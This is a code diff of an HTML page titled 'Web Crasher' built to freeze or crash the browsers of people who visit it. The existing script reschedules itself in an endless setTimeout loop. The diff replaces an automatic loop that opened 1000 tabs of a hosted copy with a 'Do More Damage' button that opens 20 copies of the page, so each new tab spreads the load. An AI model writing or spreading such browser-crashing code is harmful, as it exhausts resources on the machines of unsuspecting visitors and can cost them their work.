@@ -9,11 +9,12 @@ function f(){
   setTimeout(f,0);
 }
 f();
-let tabs = 1000;
-let url = "https://ventrium.github.io/WebCrasher/";
-for (let i = 0; i < tabs; i++) {
-    window.open(url, "_blank");
+function openTabs() {
+    for (let i = 0; i < 20; i++) {
+        window.open(location.href, "_blank");
+    }
 }
   </script>
 <title>Web Crasher</title>
 <h1>lolz</h1>
+<button onclick="openTabs()">Do More Damage</button>
